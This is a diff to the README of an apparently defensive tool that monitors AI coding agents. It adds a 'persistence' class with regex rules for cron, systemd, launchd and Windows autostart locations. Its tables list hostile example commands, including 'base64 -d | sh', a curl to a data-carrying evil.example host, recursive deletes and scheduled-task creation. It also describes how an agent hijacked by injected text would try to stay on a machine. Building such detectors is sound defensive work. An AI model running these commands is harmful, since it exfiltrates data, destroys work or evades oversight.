@@ -20,7 +20,7 @@ Framework mapping (OWASP Top 10 for LLM and Agentic Applications, OWASP MCP Top 
 
 Every tool (each command, each hook host, the library, the GitHub Action and the pre-commit hook), each run on a real-world example, with the output it printed: https://farooqazamdogar.github.io/agent-sentinel/#tools. `python tests/tool_examples.py` runs them all again in a temporary folder and says what each gave.
 
-> **Status: early version (0.22.0, alpha).** The permission policy is the dependable part. The injection detector is a set of pattern rules, not a trained model: it catches common, direct injections and undoes many cheap disguises, but it will miss reworded or translated ones, and it can flag harmless text. Treat it as an extra layer. The checks of shell commands, the launch checks in `doctor` and the audit log's hash chain raise the bar; none of them is a boundary against code that already runs as you. The proxy is tested against test servers in this repository, not yet against many third-party MCP servers, and the Linux and macOS sandboxes have had little real-world testing. There has been no independent audit. [SECURITY.md](https://github.com/FarooqAzamdogar/agent-sentinel/blob/main/SECURITY.md) lists what is covered and what is not.
+> **Status: early version (0.24.0, alpha).** The permission policy is the dependable part. The injection detector is a set of pattern rules, not a trained model: it catches common, direct injections and undoes many cheap disguises, but it will miss reworded or translated ones, and it can flag harmless text. Treat it as an extra layer. The checks of shell commands, the launch checks in `doctor` and the audit log's hash chain raise the bar; none of them is a boundary against code that already runs as you. The proxy is tested against test servers in this repository, not yet against many third-party MCP servers, and the Linux and macOS sandboxes have had little real-world testing. There has been no independent audit. [SECURITY.md](https://github.com/FarooqAzamdogar/agent-sentinel/blob/main/SECURITY.md) lists what is covered and what is not.
 
 Not to be confused with "AgentSentinel", a research system from a 2025 paper that monitors agents with a language model. This project uses no model: every check is a rule you can read and test.
 
@@ -168,7 +168,7 @@ Two are for the [Claude Code hooks](#claude-code-hooks) and use Claude Code's to
 
 | Template | What it allows |
 |---|---|
-| `claude-code` | Claude Code's own tools. Credential folders stay out of reach. A write to an agent's settings or instruction files is asked about. So is a Bash or PowerShell command that reaches the network, installs packages, writes agent settings, hides what it runs or may destroy work that cannot be got back (`git reset --hard`, `git clean -f`, a force push, a recursive delete outside the working folder: see [Destructive commands](#destructive-commands)). MCP tools are asked about. Once the agent has read both web content and private files, nothing more may be sent out. |
+| `claude-code` | Claude Code's own tools. Credential folders stay out of reach. A write to an agent's settings or instruction files is asked about. So is a Bash or PowerShell command that reaches the network, installs packages, writes agent settings, hides what it runs, may destroy work that cannot be got back (`git reset --hard`, `git clean -f`, a force push, a recursive delete outside the working folder: see [Destructive commands](#destructive-commands)), or leaves something that runs later (a cron job, a scheduled task, a service: see [Persistence](#persistence)). MCP tools are asked about. Once the agent has read both web content and private files, nothing more may be sent out. |
 | `claude-code-strict` | Like `claude-code`, but it refuses what that template asks about, and also any command that names a credential file or a host that looks like it carries data. WebFetch URLs must be short. After untrusted content, a person is asked before anything is sent out. Medium injection findings are blocked, and results that hold a secret are withheld. |
 
 Three more are for the hooks of other hosts and use those hosts' tool names. Their adapters were written from documentation and have not been run against their host:
@@ -496,6 +496,11 @@ In hook mode, tool names are Claude Code's names, so the policy needs rules for 
         {
           "arg": "file_path",
           "pattern": "(^|[\\s\\\\/:@='\\\"`<>|;&(,{\\u2018-\\u201e])(site|dist)-p(~[0-9]|ackages([. ]*:|\\.?[\\\\/]+((agent_sentinel(_mcp)?|sitecustomize|usercustomize)\\b|[^\\\\/]*(\\.(pth|start)\\b|~[0-9]))|[\\\\/. ]*$))|^(?=[\\s\\S]*(^|[\\s\\\\/:@='\\\"`<>|;&(,{\\u2018-\\u201e])(site|dist)-packages)[\\s\\S]*?(?:[^\\\\/:][\\\\/]{2,}|(^|[\\\\/:])(?!\\.\\.?[\\\\/])[^\\\\/:]+[\\\\/]+\\.\\.?([\\\\/]|$))"
+        },
+        {
+          "arg": "file_path",
+          "pattern": "(^|[\\\\/:])(Library[\\\\/]Launch(Agents|Daemons)|\\.config[\\\\/](autostart|systemd[\\\\/]user)|etc[\\\\/](systemd[\\\\/]system|cron\\.(d|hourly|daily|weekly|monthly)|crontab|init\\.d|rc\\.local)|var[\\\\/]spool[\\\\/]cron|Start Menu[\\\\/]Programs[\\\\/]Startup)[. ]*([\\\\/]|$)",
+          "action": "ask"
         }
       ]
     },
@@ -528,6 +533,11 @@ In hook mode, tool names are Claude Code's names, so the policy needs rules for 
         {
           "arg": "file_path",
           "pattern": "(^|[\\s\\\\/:@='\\\"`<>|;&(,{\\u2018-\\u201e])(site|dist)-p(~[0-9]|ackages([. ]*:|\\.?[\\\\/]+((agent_sentinel(_mcp)?|sitecustomize|usercustomize)\\b|[^\\\\/]*(\\.(pth|start)\\b|~[0-9]))|[\\\\/. ]*$))|^(?=[\\s\\S]*(^|[\\s\\\\/:@='\\\"`<>|;&(,{\\u2018-\\u201e])(site|dist)-packages)[\\s\\S]*?(?:[^\\\\/:][\\\\/]{2,}|(^|[\\\\/:])(?!\\.\\.?[\\\\/])[^\\\\/:]+[\\\\/]+\\.\\.?([\\\\/]|$))"
+        },
+        {
+          "arg": "file_path",
+          "pattern": "(^|[\\\\/:])(Library[\\\\/]Launch(Agents|Daemons)|\\.config[\\\\/](autostart|systemd[\\\\/]user)|etc[\\\\/](systemd[\\\\/]system|cron\\.(d|hourly|daily|weekly|monthly)|crontab|init\\.d|rc\\.local)|var[\\\\/]spool[\\\\/]cron|Start Menu[\\\\/]Programs[\\\\/]Startup)[. ]*([\\\\/]|$)",
+          "action": "ask"
         }
       ]
     },
@@ -560,6 +570,11 @@ In hook mode, tool names are Claude Code's names, so the policy needs rules for 
         {
           "arg": "file_path",
           "pattern": "(^|[\\s\\\\/:@='\\\"`<>|;&(,{\\u2018-\\u201e])(site|dist)-p(~[0-9]|ackages([. ]*:|\\.?[\\\\/]+((agent_sentinel(_mcp)?|sitecustomize|usercustomize)\\b|[^\\\\/]*(\\.(pth|start)\\b|~[0-9]))|[\\\\/. ]*$))|^(?=[\\s\\S]*(^|[\\s\\\\/:@='\\\"`<>|;&(,{\\u2018-\\u201e])(site|dist)-packages)[\\s\\S]*?(?:[^\\\\/:][\\\\/]{2,}|(^|[\\\\/:])(?!\\.\\.?[\\\\/])[^\\\\/:]+[\\\\/]+\\.\\.?([\\\\/]|$))"
+        },
+        {
+          "arg": "file_path",
+          "pattern": "(^|[\\\\/:])(Library[\\\\/]Launch(Agents|Daemons)|\\.config[\\\\/](autostart|systemd[\\\\/]user)|etc[\\\\/](systemd[\\\\/]system|cron\\.(d|hourly|daily|weekly|monthly)|crontab|init\\.d|rc\\.local)|var[\\\\/]spool[\\\\/]cron|Start Menu[\\\\/]Programs[\\\\/]Startup)[. ]*([\\\\/]|$)",
+          "action": "ask"
         }
       ]
     },
@@ -592,6 +607,11 @@ In hook mode, tool names are Claude Code's names, so the policy needs rules for 
         {
           "arg": "notebook_path",
           "pattern": "(^|[\\s\\\\/:@='\\\"`<>|;&(,{\\u2018-\\u201e])(site|dist)-p(~[0-9]|ackages([. ]*:|\\.?[\\\\/]+((agent_sentinel(_mcp)?|sitecustomize|usercustomize)\\b|[^\\\\/]*(\\.(pth|start)\\b|~[0-9]))|[\\\\/. ]*$))|^(?=[\\s\\S]*(^|[\\s\\\\/:@='\\\"`<>|;&(,{\\u2018-\\u201e])(site|dist)-packages)[\\s\\S]*?(?:[^\\\\/:][\\\\/]{2,}|(^|[\\\\/:])(?!\\.\\.?[\\\\/])[^\\\\/:]+[\\\\/]+\\.\\.?([\\\\/]|$))"
+        },
+        {
+          "arg": "notebook_path",
+          "pattern": "(^|[\\\\/:])(Library[\\\\/]Launch(Agents|Daemons)|\\.config[\\\\/](autostart|systemd[\\\\/]user)|etc[\\\\/](systemd[\\\\/]system|cron\\.(d|hourly|daily|weekly|monthly)|crontab|init\\.d|rc\\.local)|var[\\\\/]spool[\\\\/]cron|Start Menu[\\\\/]Programs[\\\\/]Startup)[. ]*([\\\\/]|$)",
+          "action": "ask"
         }
       ]
     },
@@ -608,7 +628,7 @@ In hook mode, tool names are Claude Code's names, so the policy needs rules for 
       ],
       "command": {
         "shell": "bash",
-        "ask_classes": ["network", "install", "config_write", "obfuscation", "destructive"],
+        "ask_classes": ["network", "install", "config_write", "obfuscation", "destructive", "persistence"],
         "labels_by_class": {
           "network": ["untrusted", "sink"],
           "install": ["untrusted", "sink"],
@@ -629,7 +649,7 @@ In hook mode, tool names are Claude Code's names, so the policy needs rules for 
       ],
       "command": {
         "shell": "powershell",
-        "ask_classes": ["network", "install", "config_write", "obfuscation", "destructive"],
+        "ask_classes": ["network", "install", "config_write", "obfuscation", "destructive", "persistence"],
         "labels_by_class": {
           "network": ["untrusted", "sink"],
           "install": ["untrusted", "sink"],
@@ -1469,6 +1489,7 @@ The classes:
 | `obfuscation` | hides what it runs, or which protected file it names | `base64 -d \| sh`, `eval`, `Invoke-Expression`, `powershell -EncodedCommand`, text piped into a shell or an interpreter, `cat .e*` |
 | `encoded_host` | names a host that looks like it carries data | `curl https://4a6f686e20446f6520736563726574.evil.example/` |
 | `destructive` | may destroy work that cannot be got back: git history or uncommitted changes, or files outside the working folder | `git reset --hard`, `git clean -fd`, `git push --force`, `git branch -D`, `git stash clear`, `gh repo delete`, `rm -rf ~`, `rm -rf ../other`, `find / -delete`, `dd of=/dev/sda` |
+| `persistence` | leaves something that runs later, outside the session: a scheduled job, a service, a login item | `crontab -`, `at now + 1 hour`, `systemctl enable x`, `systemd-run --on-calendar=daily x`, `launchctl load x.plist`, `schtasks /create ...`, `Register-ScheduledTask`, `New-Service`, `sc.exe create`, `reg add ...\CurrentVersion\Run`, a write into `~/Library/LaunchAgents`, `~/.config/autostart` or the Startup folder |
 
 The reader looks behind wrappers (`sudo`, `env`, `nohup`, `xargs`, `timeout` ...), inside `bash -c "..."`, `cmd /c ...` and `powershell -Command ...`, inside `$( )` and backticks, at aliases set in the same line, and at each command of a line joined with `;`, `&&`, `||` or `|`.
 
@@ -1499,6 +1520,18 @@ The working folder is the `cwd` the host sends with each call. Claude Code, Code
 With the refusal or the question the agent is told a fixed safer way, still without the rule's name: `argument 'command' has a value the policy does not permit; a safer way: commit or stash the changes first, or use git reset --soft or --keep (ref 1139d464)`. Claude Code's own prompt does not show it. A line in two classes is judged by the first of them in the order of the class table, so where a policy names `network` too, `git push --force` is judged as `network` and no safer way is given.
 
 The templates: `claude-code` and `copilot` ask about `destructive`; `codex`, `cursor`, `gemini` and `qwen`, whose hosts cannot ask from a hook, refuse it; `claude-code-strict` refuses it, as it refuses everything `claude-code` asks about. Packs for cloud command-line tools, databases and Kubernetes (`aws s3 rm --recursive`, `DROP TABLE`, `kubectl delete`) are not part of this release. `scan-repo` reports `command.destructive` for a hook's or a skill's command only where the finding does not depend on the folder it runs in (git, the root or a home folder, a `.git` folder, a device), since that folder is not known there; `doctor` does the same for a plugin's hooks.
+
+#### Persistence
+
+The class `persistence` (new in 0.23) is for a command that leaves something behind that runs later, outside the session: what an agent taken over by injected text would do to stay, and MITRE ATT&CK's techniques T1053 (scheduled task or job), T1543 (a system process created or changed) and T1547 (started at boot or logon). It finds:
+
+- **Jobs**: `crontab` given a table (a file, `-` or `-e`), `at` and `batch`.
+- **systemd**: `systemctl enable`, `reenable`, `link`, `preset`, `add-wants`, `add-requires`, `edit` and `set-default`; `systemd-run` with a timer (`--on-calendar`, `--on-active`, `--on-boot` ...).
+- **launchd**: `launchctl load`, `bootstrap`, `enable` and `submit`.
+- **Windows**: `schtasks /create` and `/change`, `Register-ScheduledTask`, `Set-ScheduledTask`, `Register-ScheduledJob`, `New-Service`, `sc.exe create` and `config` (in PowerShell a bare `sc` is `Set-Content`), `reg add` to a Run key, Winlogon, Image File Execution Options or Active Setup, `reg import`, and `Set-ItemProperty` or `New-ItemProperty` on such a key.
+- **Folders whose programs start by themselves**: a write (a redirection, `cp`, `tee`, `Copy-Item` ...) into `~/Library/LaunchAgents`, `/Library/LaunchDaemons`, `~/.config/autostart`, `~/.config/systemd/user`, `/etc/systemd/system`, `/etc/cron.d` and the other cron folders, `/etc/init.d`, `/etc/rc.local`, `/var/spool/cron` or the Startup folder of the Start menu.
+
+What stays ordinary: listing, reading, testing and removing (`crontab -l`, `crontab -r`, `atq`, `systemctl status`, `systemctl disable`, `launchctl list`, `schtasks /query`, `schtasks /delete`, `reg query`, `Get-ScheduledTask`), `systemd-run` without a timer, and `reg add` to any other key. The shell's own start-up files (`.bashrc`, `.zshrc`, `$PROFILE`) and git hooks were protected before, as `config_write`, and stay so. Since 0.24 the templates' file tools (Claude Code's `Write`, `Edit`, `MultiEdit` and `NotebookEdit`, Codex's `apply_patch`, Cursor's `Write`, Gemini CLI's `write_file` and `replace`, Qwen Code's `write_file`, `edit` and `notebook_edit`) may not write into the same folders either: `claude-code` asks, the others refuse (Copilot's `create` and `edit` ask about every write already). The templates ask about `persistence` where they ask about `destructive`, and refuse it where they refuse that; `allow_programs` cannot lift it. `scan-repo` reports `command.persistence` for a hook's or a skill's command.
 
 **A name the shell may expand to a protected file counts as that file.** The reader cannot tell where `~/.agent-s*/policy.json`, `{.cl,x}aude/settings.json`, `{x,.claude}/settings.json`, `.cl?ude`, `~/.agent-$d/policy.json`, `.git/hoo*/pre-commit`, `.claude/sett*.json`, `.claude/settings.jso?` or `CLAUDE.m?` lands, so it treats such a word as the file it may name: a write to it is `config_write`, and any command that names one is `secret_read` **and** `obfuscation`. One wildcard character is enough, and the answer is the same whichever character it replaces: `settings.jso?`, `sett*.json`, `settings.*`, `?ettings.json` and `settings.json*` all count. The same holds for `$AGENT_SENTINEL_HOME` and `$CLAUDE_CONFIG_DIR`, for a name built in a PowerShell group (`('.agent-' + 'sentinel')`), and for a `find` that writes what it finds or a writing program fed by `xargs` from such a pipeline.
 
@@ -2458,6 +2491,7 @@ What it reports, each finding with a rule id, a level (`low`, `medium`, `high`),
 | `file.executable` | medium, high | A program in a skill or a plugin, told by its first bytes: Windows (PE: a program or a DLL, and `MZ`), Linux and other systems (ELF), macOS (Mach-O). A skill or a plugin ships text for an agent, and a program in it runs when the agent or a script is told to run it; it is not read. High for a DLL named like a library Windows keeps in its own folder (`version.dll`, `dbghelp.dll`, `winmm.dll` ...) in the same folder as a Windows program, which loads a library of that name from its own folder before the system's (side-loading); another DLL there (`python3.dll` beside `python.exe`) is medium, as the program is. A plugin is a folder that holds `.claude-plugin/` or a manifest of the table above, and everything under `.claude/plugins/` and `.agents/plugins/`; its other files are looked at for this alone. |
 | `command.network`, `command.install`, `command.secret_read`, `command.config_write` | medium | What the [command reader](#command-rules) finds in such a command. |
 | `command.obfuscation`, `command.encoded_host` | high | The command hides what it runs, or names a host that looks like it carries data. |
+| `command.persistence` | medium | The command leaves something that runs later, outside the session: a cron or at job, a systemd unit enabled or a timer, a launchd job, a scheduled task, a service, a Run key, a write into a folder whose programs start by themselves. See [Persistence](#persistence). |
 | `command.destructive` | medium | The command may destroy work that cannot be got back: a git command that loses history or uncommitted changes, `gh repo delete`, a recursive delete of the root, a home folder or a `.git` folder, a write to a device. A delete whose meaning depends on the folder the command runs in (`rm -rf build`, `rm -rf ../x`) is not reported, since that folder is not known here. See [Destructive commands](#destructive-commands). |
 | `command.unreadable` | medium | The command cannot be read with certainty, so what it does is not known. A command that starts with a variable is one. |
 | `codeblock.obfuscation`, `codeblock.encoded_host` | high | A command written in a shell block of an instruction file or a skill (a fenced block labelled `bash`, `sh`, `shell`, `zsh`, `console`, `powershell`, `pwsh` or `ps1`, and the `$ ` lines of an unlabelled one) hides what it runs (`echo ... \| base64 -d \| bash`, `powershell -EncodedCommand`), or names a host that looks like it carries data. Each line is read with the [command reader](#command-rules); a line it cannot read is passed over, and `eval "$(ssh-agent -s)"` and the like, which set the shell up from a program's output, are not reported. |
@@ -3255,7 +3289,7 @@ No exception is drafted, and `explain` says why, for:
 - the address checks the templates ship for a tool that fetches (`fetch`, `WebFetch`, the `playwright` pack's `browser_navigate` and `browser_tabs`): this machine, the local network and the cloud metadata services. And a pack's own check, such as the `postgres` pack's one statement;
 - the secret guard, canaries and known values (`secrets`, `secrets.*`);
 - content withheld for prompt injection (`injection`), and tools removed from the list (`quarantine`, `schema.remote_refs`);
-- the command classes that are about what a command does: `secret_read`, `config_write`, `obfuscation`, `encoded_host`, `destructive`, and a command that cannot be read (`unreadable`);
+- the command classes that are about what a command does: `secret_read`, `config_write`, `obfuscation`, `encoded_host`, `destructive`, `persistence`, and a command that cannot be read (`unreadable`);
 - the method table (`protocol.method`), whose way out is `--allow-method` on the proxy's command line;
 - changes to the settings or the policy during a session (`hook.config_changes`, `hook.policy_changes`), a server from an unlisted source (`tools.NAME.sources`), elicitations, schema checks, and everything no policy setting decides (`malformed`, `unscannable`, `session`, `hook_failed`, `audit_required`, `include_context`);
 - a call a person refused, or that nobody could be asked about;
